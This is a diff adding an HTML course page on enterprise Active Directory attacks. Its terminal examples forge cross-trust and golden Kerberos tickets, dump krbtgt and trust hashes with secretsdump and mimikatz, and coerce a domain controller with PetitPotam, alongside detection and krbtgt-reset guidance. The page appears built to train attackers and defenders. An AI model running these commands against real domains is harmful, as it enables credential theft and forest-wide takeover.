@@ -1,0 +1,839 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>AD Enterprise Room | Cyber Academy</title>
+<style>
+:root{--bg:#0b0f14;--bg-card:#111820;--bg-card-hover:#161f2b;--sidebar-bg:#0d1117;--sidebar-w:260px;--text:#e2e8f0;--text-muted:#94a3b8;--text-dim:#64748b;--primary:#10b981;--primary-hover:#059669;--secondary:#06b6d4;--danger:#ef4444;--warning:#f59e0b;--purple:#8b5cf6;--border:#1e293b;--border-light:#334155;--radius:12px;--radius-sm:8px;--shadow:0 4px 24px rgba(0,0,0,0.4);--transition:all 0.2s ease;font-family:Inter,system-ui,-apple-system,sans-serif}
+*{margin:0;padding:0;box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{background:var(--bg);color:var(--text);font-size:15px;line-height:1.65;overflow-x:hidden}
+h1,h2,h3,h4{font-family:Space Grotesk,Inter,sans-serif;font-weight:600;line-height:1.25}
+h1{font-size:2.25rem}h2{font-size:1.75rem}h3{font-size:1.35rem}h4{font-size:1.1rem}
+a{color:var(--secondary);text-decoration:none;transition:var(--transition)}a:hover{color:var(--primary)}
+code{background:var(--bg-card);padding:2px 6px;border-radius:4px;font-size:0.9em;color:var(--secondary);font-family:JetBrains Mono,monospace}
+pre{background:var(--bg-card);padding:16px;border-radius:var(--radius-sm);overflow-x:auto;border:1px solid var(--border);margin:12px 0}pre code{background:none;padding:0;color:var(--text)}
+.container{display:flex;min-height:100vh}
+.sidebar{position:fixed;top:0;left:0;width:var(--sidebar-w);height:100vh;background:var(--sidebar-bg);border-right:1px solid var(--border);padding:24px 0;overflow-y:auto;z-index:100}
+.sidebar-header{padding:0 24px 20px;border-bottom:1px solid var(--border);margin-bottom:16px}
+.sidebar-header h1{font-size:1.25rem;color:var(--primary);margin-bottom:4px}
+.sidebar-header p{font-size:0.8rem;color:var(--text-dim)}
+.sidebar-nav{padding:0 12px}
+.nav-section{margin-bottom:16px}
+.nav-section-title{font-size:0.7rem;text-transform:uppercase;letter-spacing:0.1em;color:var(--text-dim);padding:8px 12px;font-weight:600}
+.nav-link{display:flex;align-items:center;gap:10px;padding:10px 12px;border-radius:var(--radius-sm);color:var(--text-muted);font-size:0.9rem;transition:var(--transition);cursor:pointer}
+.nav-link:hover{background:var(--bg-card);color:var(--text)}
+.nav-link.active{background:rgba(16,185,129,0.1);color:var(--primary);border-left:3px solid var(--primary)}
+.nav-link .phase-badge{width:24px;height:24px;border-radius:6px;display:flex;align-items:center;justify-content:center;font-size:0.75rem;font-weight:600;flex-shrink:0}
+.phase-badge.green{background:rgba(16,185,129,0.2);color:var(--primary)}
+.phase-badge.cyan{background:rgba(6,182,212,0.2);color:var(--secondary)}
+.phase-badge.red{background:rgba(239,68,68,0.2);color:var(--danger)}
+.phase-badge.yellow{background:rgba(245,158,11,0.2);color:var(--warning)}
+.phase-badge.purple{background:rgba(139,92,246,0.2);color:var(--purple)}
+.main{margin-left:var(--sidebar-w);flex:1;padding:40px 48px;max-width:calc(100vw - var(--sidebar-w))}
+.section{margin-bottom:64px;scroll-margin-top:24px}
+.section-header{margin-bottom:24px;padding-bottom:16px;border-bottom:1px solid var(--border)}
+.section-header h2{margin-bottom:8px}
+.section-header p{color:var(--text-muted);font-size:1rem}
+.badge{display:inline-flex;align-items:center;gap:6px;padding:4px 10px;border-radius:20px;font-size:0.75rem;font-weight:600;margin-right:8px;margin-bottom:8px}
+.badge-green{background:rgba(16,185,129,0.15);color:var(--primary);border:1px solid rgba(16,185,129,0.3)}
+.badge-cyan{background:rgba(6,182,212,0.15);color:var(--secondary);border:1px solid rgba(6,182,212,0.3)}
+.badge-red{background:rgba(239,68,68,0.15);color:var(--danger);border:1px solid rgba(239,68,68,0.3)}
+.badge-yellow{background:rgba(245,158,11,0.15);color:var(--warning);border:1px solid rgba(245,158,11,0.3)}
+.badge-purple{background:rgba(139,92,246,0.15);color:var(--purple);border:1px solid rgba(139,92,246,0.3)}
+.card{background:var(--bg-card);border:1px solid var(--border);border-radius:var(--radius);padding:24px;margin-bottom:20px;transition:var(--transition)}
+.card:hover{border-color:var(--border-light);background:var(--bg-card-hover)}
+.card-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(320px,1fr));gap:20px;margin-bottom:24px}
+.card-title{display:flex;align-items:center;gap:12px;margin-bottom:12px}
+.card-title h3{margin:0}
+.card-icon{width:40px;height:40px;border-radius:10px;display:flex;align-items:center;justify-content:center;font-size:1.2rem}
+.card-icon.green{background:rgba(16,185,129,0.15);color:var(--primary)}
+.card-icon.cyan{background:rgba(6,182,212,0.15);color:var(--secondary)}
+.card-icon.red{background:rgba(239,68,68,0.15);color:var(--danger)}
+.card-icon.yellow{background:rgba(245,158,11,0.15);color:var(--warning)}
+.card-icon.purple{background:rgba(139,92,246,0.15);color:var(--purple)}
+.terminal{background:#0a0e14;border:1px solid var(--border);border-radius:var(--radius-sm);overflow:hidden;margin:16px 0}
+.terminal-header{background:#161b22;padding:10px 16px;display:flex;align-items:center;gap:8px;border-bottom:1px solid var(--border)}
+.terminal-dot{width:12px;height:12px;border-radius:50%}
+.terminal-dot.red{background:#ff5f56}.terminal-dot.yellow{background:#ffbd2e}.terminal-dot.green{background:#27c93f}
+.terminal-title{font-size:0.8rem;color:var(--text-dim);margin-left:8px;font-family:JetBrains Mono,monospace}
+.terminal-body{padding:16px;font-family:JetBrains Mono,monospace;font-size:0.85rem;line-height:1.7;color:var(--text);overflow-x:auto}
+.terminal-body .prompt{color:var(--primary);user-select:none}
+.terminal-body .cmd{color:var(--text)}
+.terminal-body .output{color:var(--text-muted)}
+.terminal-body .error{color:var(--danger)}
+.terminal-body .success{color:var(--primary)}
+.terminal-body .highlight{color:var(--warning)}
+.accordion{margin-bottom:12px}
+.accordion-header{background:var(--bg-card);border:1px solid var(--border);border-radius:var(--radius-sm);padding:16px 20px;cursor:pointer;display:flex;justify-content:space-between;align-items:center;transition:var(--transition)}
+.accordion-header:hover{border-color:var(--border-light)}
+.accordion-header.active{border-color:var(--primary);background:rgba(16,185,129,0.05)}
+.accordion-header h4{margin:0;font-size:1rem}
+.accordion-arrow{transition:transform 0.2s ease;color:var(--text-dim)}
+.accordion-header.active .accordion-arrow{transform:rotate(180deg);color:var(--primary)}
+.accordion-content{max-height:0;overflow:hidden;transition:max-height 0.3s ease;background:var(--bg-card);border:1px solid var(--border);border-top:none;border-radius:0 0 var(--radius-sm) var(--radius-sm)}
+.accordion-content.open{max-height:2000px}
+.accordion-body{padding:20px}
+.attack-chain{display:flex;align-items:center;gap:12px;flex-wrap:wrap;margin:20px 0;padding:20px;background:var(--bg-card);border:1px solid var(--border);border-radius:var(--radius)}
+.chain-step{background:var(--bg);padding:12px 16px;border-radius:var(--radius-sm);text-align:center;min-width:120px;border:1px solid var(--border)}
+.chain-step .step-num{font-size:0.7rem;color:var(--text-dim);margin-bottom:4px}
+.chain-step .step-label{font-size:0.85rem;font-weight:600}
+.chain-arrow{color:var(--text-dim);font-size:1.2rem}
+.quiz-container{background:var(--bg-card);border:1px solid var(--border);border-radius:var(--radius);padding:24px;margin:20px 0}
+.quiz-question{font-size:1.1rem;font-weight:600;margin-bottom:16px}
+.quiz-options{display:flex;flex-direction:column;gap:10px}
+.quiz-option{padding:14px 18px;background:var(--bg);border:1px solid var(--border);border-radius:var(--radius-sm);cursor:pointer;transition:var(--transition)}
+.quiz-option:hover{border-color:var(--border-light)}
+.quiz-option.selected{border-color:var(--primary);background:rgba(16,185,129,0.1)}
+.quiz-option.correct{border-color:var(--primary);background:rgba(16,185,129,0.15)}
+.quiz-option.incorrect{border-color:var(--danger);background:rgba(239,68,68,0.1)}
+.quiz-btn{margin-top:16px;padding:10px 24px;background:var(--primary);color:#000;border:none;border-radius:var(--radius-sm);font-weight:600;cursor:pointer;transition:var(--transition)}
+.quiz-btn:hover{background:var(--primary-hover)}
+.quiz-result{margin-top:12px;padding:12px;border-radius:var(--radius-sm);font-weight:500}
+.quiz-result.success{background:rgba(16,185,129,0.1);color:var(--primary)}
+.quiz-result.error{background:rgba(239,68,68,0.1);color:var(--danger)}
+.stat-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:16px;margin:20px 0}
+.stat-card{background:var(--bg);border:1px solid var(--border);border-radius:var(--radius-sm);padding:20px;text-align:center}
+.stat-value{font-size:2rem;font-weight:700;font-family:Space Grotesk,sans-serif}
+.stat-value.green{color:var(--primary)}.stat-value.cyan{color:var(--secondary)}.stat-value.red{color:var(--danger)}.stat-value.yellow{color:var(--warning)}.stat-value.purple{color:var(--purple)}
+.stat-label{font-size:0.85rem;color:var(--text-muted);margin-top:4px}
+.progress-bar{height:8px;background:var(--bg);border-radius:4px;overflow:hidden;margin:8px 0}
+.progress-fill{height:100%;border-radius:4px;transition:width 0.5s ease}
+.progress-fill.green{background:var(--primary)}.progress-fill.cyan{background:var(--secondary)}.progress-fill.red{background:var(--danger)}.progress-fill.yellow{background:var(--warning)}.progress-fill.purple{background:var(--purple)}
+table{width:100%;border-collapse:collapse;margin:16px 0}
+th,td{padding:12px 16px;text-align:left;border-bottom:1px solid var(--border)}
+th{background:var(--bg);font-weight:600;font-size:0.85rem;text-transform:uppercase;letter-spacing:0.05em;color:var(--text-dim)}
+td{font-size:0.95rem}tr:hover td{background:var(--bg-card-hover)}
+.tag{display:inline-block;padding:2px 8px;border-radius:4px;font-size:0.75rem;font-weight:600;margin-right:4px}
+.tag-green{background:rgba(16,185,129,0.2);color:var(--primary)}
+.tag-red{background:rgba(239,68,68,0.2);color:var(--danger)}
+.tag-yellow{background:rgba(245,158,11,0.2);color:var(--warning)}
+.tag-cyan{background:rgba(6,182,212,0.2);color:var(--secondary)}
+.tag-purple{background:rgba(139,92,246,0.2);color:var(--purple)}
+.callout{padding:16px 20px;border-radius:var(--radius-sm);margin:16px 0;border-left:4px solid}
+.callout-info{background:rgba(6,182,212,0.1);border-color:var(--secondary);color:var(--text-muted)}
+.callout-warning{background:rgba(245,158,11,0.1);border-color:var(--warning);color:var(--text-muted)}
+.callout-danger{background:rgba(239,68,68,0.1);border-color:var(--danger);color:var(--text-muted)}
+.callout-success{background:rgba(16,185,129,0.1);border-color:var(--primary);color:var(--text-muted)}
+.tab-container{margin:20px 0}
+.tab-nav{display:flex;gap:4px;border-bottom:1px solid var(--border);margin-bottom:16px}
+.tab-btn{padding:10px 20px;background:none;border:none;color:var(--text-muted);cursor:pointer;font-weight:500;border-bottom:2px solid transparent;transition:var(--transition)}
+.tab-btn:hover{color:var(--text)}
+.tab-btn.active{color:var(--primary);border-bottom-color:var(--primary)}
+.tab-content{display:none}
+.tab-content.active{display:block}
+@media(max-width:1024px){.sidebar{transform:translateX(-100%);transition:transform 0.3s ease}.sidebar.open{transform:translateX(0)}.main{margin-left:0;padding:24px}.mobile-toggle{display:block;position:fixed;top:16px;right:16px;z-index:200;background:var(--bg-card);border:1px solid var(--border);border-radius:var(--radius-sm);padding:10px;cursor:pointer}}
+@media(min-width:1025px){.mobile-toggle{display:none}}
+</style>
+</head>
+<body>
+<div class="mobile-toggle" onclick="document.querySelector('.sidebar').classList.toggle('open')">&#9776;</div>
+<div class="container">
+<aside class="sidebar">
+<div class="sidebar-header">
+<h1>Enterprise Room</h1>
+<p>Advanced AD Attack Chains</p>
+</div>
+<nav class="sidebar-nav">
+<div class="nav-section">
+<div class="nav-section-title">Foundation</div>
+<div class="nav-link active" data-target="overview"><span class="phase-badge green">01</span>Overview & Architecture</div>
+<div class="nav-link" data-target="trusts"><span class="phase-badge cyan">02</span>Trust Relationships</div>
+</div>
+<div class="nav-section">
+<div class="nav-section-title">Cross-Domain Attacks</div>
+<div class="nav-link" data-target="trust-exploit"><span class="phase-badge red">03</span>Trust Exploitation</div>
+<div class="nav-link" data-target="sid-history"><span class="phase-badge yellow">04</span>SID History Abuse</div>
+<div class="nav-link" data-target="krbtgt"><span class="phase-badge purple">05</span>KRBTGT & Golden Ticket</div>
+</div>
+<div class="nav-section">
+<div class="nav-section-title">Forest Attacks</div>
+<div class="nav-link" data-target="forest-sync"><span class="phase-badge red">06</span>Forest-to-Forest Sync</div>
+<div class="nav-link" data-target="adminsdholder"><span class="phase-badge yellow">07</span>AdminSDHolder & ACLs</div>
+</div>
+<div class="nav-section">
+<div class="nav-section-title">Cloud Bridge</div>
+<div class="nav-link" data-target="azure-connect"><span class="phase-badge cyan">08</span>Azure AD Connect</div>
+<div class="nav-link" data-target="cloud-sync"><span class="phase-badge purple">09</span>Cloud-to-OnPrem</div>
+</div>
+<div class="nav-section">
+<div class="nav-section-title">Persistence</div>
+<div class="nav-link" data-target="enterprise-persist"><span class="phase-badge red">10</span>Enterprise Persistence</div>
+<div class="nav-link" data-target="detection"><span class="phase-badge green">11</span>Detection & Defense</div>
+</div>
+<div class="nav-section">
+<div class="nav-section-title">Assessment</div>
+<div class="nav-link" data-target="quiz"><span class="phase-badge cyan">12</span>Knowledge Check</div>
+</div>
+</nav>
+</aside>
+<main class="main">
+<section id="overview" class="section">
+<div class="section-header">
+<h2>Enterprise Room Overview</h2>
+<p>Master advanced Active Directory attack chains that span multiple domains, forests, and cloud environments. This module covers the techniques used by sophisticated threat actors to achieve enterprise-wide compromise.</p>
+</div>
+<div class="stat-grid">
+<div class="stat-card"><div class="stat-value red">12</div><div class="stat-label">Attack Phases</div></div>
+<div class="stat-card"><div class="stat-value cyan">8</div><div class="stat-label">Cross-Domain Techniques</div></div>
+<div class="stat-card"><div class="stat-value purple">6</div><div class="stat-label">Cloud Bridge Methods</div></div>
+<div class="stat-card"><div class="stat-value yellow">4</div><div class="stat-label">Persistence Vectors</div></div>
+</div>
+<div class="attack-chain">
+<div class="chain-step"><div class="step-num">PHASE 1</div><div class="step-label">Recon</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">PHASE 2</div><div class="step-label">Trust Map</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">PHASE 3</div><div class="step-label">Cross-Domain</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">PHASE 4</div><div class="step-label">Forest Sync</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">PHASE 5</div><div class="step-label">Cloud Bridge</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">PHASE 6</div><div class="step-label">Persistence</div></div>
+</div>
+<div class="card-grid">
+<div class="card">
+<div class="card-title"><div class="card-icon green">&#127970;</div><h3>Multi-Domain Environments</h3></div>
+<p>Enterprise AD forests typically contain multiple domains organized by geography, business unit, or security boundary. Understanding domain trees, forests, and trust relationships is critical for lateral movement across the entire infrastructure.</p>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon cyan">&#9729;&#65039;</div><h3>Hybrid Cloud Integration</h3></div>
+<p>Most enterprises sync on-premises AD with Azure AD/Entra ID using Azure AD Connect. This creates a bridge between traditional Kerberos authentication and modern OAuth/SAML flows, opening unique attack paths.</p>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon red">&#128279;</div><h3>Trust Exploitation</h3></div>
+<p>Domain and forest trusts enable authentication across security boundaries. Misconfigured trusts, SID filtering gaps, and selective authentication weaknesses allow attackers to pivot from a compromised domain to the entire forest.</p>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon purple">&#128081;</div><h3>Enterprise Persistence</h3></div>
+<p>Advanced persistence techniques target the forest root domain, Azure AD Connect service accounts, and replication mechanisms. These methods survive individual domain rebuilds and require coordinated remediation.</p>
+</div>
+</div>
+<div class="callout callout-warning">
+<strong>Prerequisites:</strong> Complete all previous modules (AD Basics, Enumeration, Initial Access, Post-Exploitation) before attempting enterprise-level attacks. This module assumes familiarity with Kerberos, NTLM, DCSync, and basic lateral movement.
+</div>
+</section>
+
+<section id="trusts" class="section">
+<div class="section-header">
+<h2>Trust Relationships Deep Dive</h2>
+<p>Active Directory trusts are the foundation of cross-domain authentication. Understanding trust types, direction, and transitivity is essential for mapping attack paths across the enterprise.</p>
+</div>
+<div class="card-grid">
+<div class="card">
+<div class="card-title"><div class="card-icon cyan">&#8596;&#65039;</div><h3>Trust Types</h3></div>
+<table>
+<tr><th>Type</th><th>Scope</th><th>Transitive</th><th>Direction</th></tr>
+<tr><td>Parent-Child</td><td>Same tree</td><td><span class="tag tag-green">Yes</span></td><td>Two-way</td></tr>
+<tr><td>Tree-Root</td><td>Same forest</td><td><span class="tag tag-green">Yes</span></td><td>Two-way</td></tr>
+<tr><td>External</td><td>Different forest</td><td><span class="tag tag-red">No</span></td><td>Configurable</td></tr>
+<tr><td>Forest</td><td>Different forest</td><td><span class="tag tag-green">Yes</span></td><td>Two-way</td></tr>
+<tr><td>Shortcut</td><td>Same forest</td><td><span class="tag tag-green">Yes</span></td><td>Configurable</td></tr>
+<tr><td>Realm</td><td>Kerberos realm</td><td>Configurable</td><td>Configurable</td></tr>
+</table>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon yellow">&#128269;</div><h3>Enumerating Trusts</h3></div>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">PowerShell - Trust Enumeration</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Get-ADTrust -Filter *</span>
+<span class="output">DistinguishedName : CN=corp.root.local,CN=System,DC=root,DC=local</span>
+<span class="output">Name              : corp.root.local</span>
+<span class="output">Direction         : Bidirectional</span>
+<span class="output">TrustType         : ParentChild</span>
+<span class="output">SIDFilteringQuarantined : True</span>
+
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">[System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain().GetAllTrustRelationships()</span>
+<span class="output">SourceName          TargetName          TrustType   Direction</span>
+<span class="output">----------          ----------          ---------   ---------</span>
+<span class="output">root.local          corp.root.local     ParentChild Bidirectional</span>
+<span class="output">root.local          eu.root.local       TreeRoot    Bidirectional</span>
+</div>
+</div>
+</div>
+</div>
+<div class="accordion">
+<div class="accordion-header" onclick="toggleAccordion(this)">
+<h4>SID Filtering &amp; Quarantine</h4>
+<span class="accordion-arrow">&#9660;</span>
+</div>
+<div class="accordion-content">
+<div class="accordion-body">
+<p>SID filtering prevents privilege escalation across trust boundaries by stripping SIDs from authentication requests that don't belong to the authenticating domain.</p>
+<div class="callout callout-danger">
+<strong>Critical:</strong> When SID filtering is disabled (SID History Quarantine = False), attackers can inject Enterprise Admin SIDs into cross-trust tickets and gain forest-wide access.
+</div>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Checking SID Filtering Status</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Get-ADTrust -Filter "SIDFilteringQuarantined -eq $false"</span>
+<span class="error">Name              : external-partner.com</span>
+<span class="error">SIDFilteringQuarantined : False  &larr; DANGEROUS</span>
+<span class="output">TrustType         : Forest</span>
+<span class="output">Direction         : Bidirectional</span>
+</div>
+</div>
+</div>
+</div>
+</div>
+<div class="accordion">
+<div class="accordion-header" onclick="toggleAccordion(this)">
+<h4>Selective Authentication</h4>
+<span class="accordion-arrow">&#9660;</span>
+</div>
+<div class="accordion-content">
+<div class="accordion-body">
+<p>Selective Authentication restricts which users from a trusted domain can authenticate to resources in the trusting domain. When disabled, any user from the trusted domain can access any resource.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Testing Selective Auth</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Get-ADTrust -Filter "SelectiveAuthentication -eq $false" | Select Name,SelectiveAuthentication</span>
+<span class="output">Name                    SelectiveAuthentication</span>
+<span class="output">----                    -----------------------</span>
+<span class="highlight">partner-forest.com      False  &larr; No restrictions</span>
+</div>
+</div>
+</div>
+</div>
+</div>
+</section>
+
+<section id="trust-exploit" class="section">
+<div class="section-header">
+<h2>Trust Exploitation</h2>
+<p>When trust relationships are misconfigured, attackers can leverage them to move laterally across domains and forests. This section covers the most impactful trust-based attack techniques.</p>
+</div>
+<div class="card-grid">
+<div class="card">
+<div class="card-title"><div class="card-icon red">&#128165;</div><h3>Ticket Forgery Across Trusts</h3></div>
+<p>With the trust key (inter-realm TGT key), you can forge cross-domain TGTs. This requires extracting the trust password hash from the trusting domain's DC.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Impacket - Extract Trust Key</span></div>
+<div class="terminal-body">
+<span class="prompt">$</span> <span class="cmd">secretsdump.py -just-dc root.local/administrator@dc1.root.local</span>
+<span class="output">[+] Dumping Domain Secrets</span>
+<span class="output">root.local\krbtgt:aad3b435b51404ee:8f3a...[TRUST_KEY]:::</span>
+<span class="output">root.local\trust\$:aad3b435b51404ee:7c2b...[INTER-REALM]:::</span>
+</div>
+</div>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon yellow">&#9889;</div><h3>Printer Bug Coercion</h3></div>
+<p>Force a DC to authenticate to your attacker machine via the Printer Bug (MS-RPRN) or PetitPotam, then relay or capture the NTLM hash for cross-domain relay attacks.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">PetitPotam - DC Coercion</span></div>
+<div class="terminal-body">
+<span class="prompt">$</span> <span class="cmd">python3 PetitPotam.py -d root.local -dc-ip 10.0.1.10 10.0.2.50 dc1.root.local</span>
+<span class="success">[+] Triggered EfsRpcOpenFileRaw on dc1.root.local</span>
+<span class="output">[+] Captured NTLMv2 hash for DC1\ $</span>
+<span class="highlight">[+] Relay to child domain DC for cross-domain access</span>
+</div>
+</div>
+</div>
+</div>
+<div class="attack-chain">
+<div class="chain-step"><div class="step-num">STEP 1</div><div class="step-label">Map Trusts</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">STEP 2</div><div class="step-label">Check SID Filter</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">STEP 3</div><div class="step-label">Extract Trust Key</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">STEP 4</div><div class="step-label">Forge Cross-Ticket</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">STEP 5</div><div class="step-label">Access Target</div></div>
+</div>
+</section>
+
+<section id="sid-history" class="section">
+<div class="section-header">
+<h2>SID History Abuse</h2>
+<p>SID History allows migration of accounts between domains while preserving access to resources. When abused, it becomes one of the most powerful persistence and escalation mechanisms in AD.</p>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon yellow">&#128203;</div><h3>Understanding SID History</h3></div>
+<p>SID History is an attribute on AD objects that stores previous SIDs. During authentication, all SIDs in SID History are included in the token, granting access to resources assigned to any of those SIDs.</p>
+<div class="callout callout-danger">
+<strong>Attack Vector:</strong> If you can add a high-privilege SID (like Enterprise Admins) to your SID History, you gain those privileges across the entire forest.
+</div>
+</div>
+<div class="card-grid">
+<div class="card">
+<div class="card-title"><div class="card-icon red">&#128296;</div><h3>Adding SID History with Mimikatz</h3></div>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Mimikatz - SID History Injection</span></div>
+<div class="terminal-body">
+<span class="prompt">mimikatz #</span> <span class="cmd">lsadump::dcsync /domain:root.local /user:krbtgt</span>
+<span class="success">[DC] 'root.local\krbtgt' will be the user</span>
+<span class="output">NTLM : 8f3a7b2c1d4e5f6a7b8c9d0e1f2a3b4c</span>
+
+<span class="prompt">mimikatz #</span> <span class="cmd">kerberos::golden /user:attacker /domain:root.local /sid:S-1-5-21-1234567890-... /sids:S-1-5-21-9876543210-519 /krbtgt:8f3a7b2c1d4e5f6a7b8c9d0e1f2a3b4c /ptt</span>
+<span class="success">[Kerberos] Golden ticket generated and injected</span>
+<span class="highlight">SID S-1-5-21-...-519 = Enterprise Admins group</span>
+</div>
+</div>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon cyan">&#128269;</div><h3>Detecting SID History Abuse</h3></div>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">PowerShell - Find SID History</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Get-ADObject -Filter {sIDHistory -like "*"} -Properties sIDHistory,Name,ObjectClass</span>
+<span class="output">Name          ObjectClass   sIDHistory</span>
+<span class="output">----          -----------   ----------</span>
+<span class="highlight">svc_backup    user          {S-1-5-21-...-519}</span>
+<span class="error">migrated_acct user          {S-1-5-21-...-512, S-1-5-21-...-519}</span>
+</div>
+</div>
+<div class="callout callout-info">
+<strong>Defense:</strong> Regularly audit SID History attributes. Remove unnecessary entries and enable SID filtering on all trust boundaries.
+</div>
+</div>
+</div>
+</section>
+
+<section id="krbtgt" class="section">
+<div class="section-header">
+<h2>KRBTGT &amp; Golden Ticket Attacks</h2>
+<p>The KRBTGT account is the Kerberos Ticket Granting Ticket service account. Its password hash is the master key for the entire domain. Compromise of this hash enables unlimited Golden Ticket generation.</p>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon purple">&#127915;</div><h3>Golden Ticket Attack Chain</h3></div>
+<div class="attack-chain">
+<div class="chain-step"><div class="step-num">1</div><div class="step-label">DA Access</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">2</div><div class="step-label">Dump KRBTGT</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">3</div><div class="step-label">Forge Ticket</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">4</div><div class="step-label">Inject PTT</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">5</div><div class="step-label">Unlimited Access</div></div>
+</div>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Full Golden Ticket Execution</span></div>
+<div class="terminal-body">
+<span class="prompt">#</span> <span class="cmd">Step 1: Extract KRBTGT hash via DCSync</span>
+<span class="prompt">$</span> <span class="cmd">secretsdump.py -just-dc-user root.local/krbtgt root.local/administrator@dc1.root.local</span>
+<span class="success">[+] KRBTGT NTLM: 8f3a7b2c1d4e5f6a7b8c9d0e1f2a3b4c</span>
+
+<span class="prompt">#</span> <span class="cmd">Step 2: Get domain SID</span>
+<span class="prompt">$</span> <span class="cmd">lookupsid.py root.local/administrator:Pass123@dc1.root.local</span>
+<span class="output">Domain SID: S-1-5-21-3720294088-2345678901-1234567890</span>
+
+<span class="prompt">#</span> <span class="cmd">Step 3: Generate Golden Ticket</span>
+<span class="prompt">$</span> <span class="cmd">ticketer.py -nthash 8f3a7b2c1d4e5f6a7b8c9d0e1f2a3b4c -domain-sid S-1-5-21-3720294088-2345678901-1234567890 -domain root.local -user-id 500 administrator</span>
+<span class="success">[+] Golden Ticket saved: administrator.ccache</span>
+
+<span class="prompt">#</span> <span class="cmd">Step 4: Use ticket for DCSync on any DC</span>
+<span class="prompt">$</span> <span class="cmd">export KRB5CCNAME=administrator.ccache</span>
+<span class="prompt">$</span> <span class="cmd">secretsdump.py -k -no-pass dc1.root.local</span>
+<span class="success">[+] Full domain dump achieved</span>
+</div>
+</div>
+</div>
+<div class="card-grid">
+<div class="card">
+<div class="card-title"><div class="card-icon green">&#128737;&#65039;</div><h3>Golden Ticket Detection</h3></div>
+<ul style="list-style:none;padding:0">
+<li style="padding:8px 0;border-bottom:1px solid var(--border)"><span class="tag tag-red">Event 4769</span> Ticket requests with 10+ year lifetime</li>
+<li style="padding:8px 0;border-bottom:1px solid var(--border)"><span class="tag tag-yellow">Event 4769</span> PAC not present in TGS requests</li>
+<li style="padding:8px 0;border-bottom:1px solid var(--border)"><span class="tag tag-cyan">Anomaly</span> User ID 500 (Administrator) ticket requests from non-DC</li>
+<li style="padding:8px 0"><span class="tag tag-purple">Behavior</span> Authentication from unusual hours/locations</li>
+</ul>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon red">&#128260;</div><h3>KRBTGT Password Reset</h3></div>
+<p>Resetting the KRBTGT password invalidates all existing Golden Tickets. Must be done <strong>twice</strong> to fully rotate the key due to AD's password history mechanism.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Reset KRBTGT Password</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Set-ADAccountPassword -Identity krbtgt -NewPassword (ConvertTo-SecureString -AsPlainText "N3wS3cur3P@ss!" -Force)</span>
+<span class="success">[+] First reset complete - wait 24 hours</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Second reset after replication</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Set-ADAccountPassword -Identity krbtgt -NewPassword (ConvertTo-SecureString -AsPlainText "N3wS3cur3P@ss2!" -Force)</span>
+<span class="success">[+] Second reset complete - all Golden Tickets invalidated</span>
+</div>
+</div>
+</div>
+</div>
+</section>
+
+<section id="forest-sync" class="section">
+<div class="section-header">
